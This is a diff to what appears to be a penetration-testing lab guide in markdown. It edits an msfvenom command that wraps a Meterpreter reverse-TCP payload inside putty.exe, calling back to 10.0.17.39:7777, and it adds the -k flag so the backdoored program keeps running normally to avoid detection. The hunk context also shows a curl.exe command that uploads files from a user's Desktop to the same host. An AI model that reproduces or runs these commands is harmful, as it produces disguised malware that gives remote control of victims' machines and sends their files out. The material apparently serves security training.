@@ -133,10 +133,11 @@ curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\Users\champuser\Des
 ## Inject a listener with msfvenom
 On Kali:
 ```
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.39 LPORT=7777 -f exe -x ~/Desktop/putty.exe -o ~/Desktop/putty_bd.exe
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.39 LPORT=7777 -f exe -x ~/Desktop/putty.exe -k -o ~/Desktop/putty_bd.exe
 ```
 ### Key Flags to know
 `-x` - use the real putty.exe as the template<br>
+`-k` - keeps the original execution untouched to not disturb operability<br>
 `-o` - output the backdoored binary
 
 ## Transfer Putty 
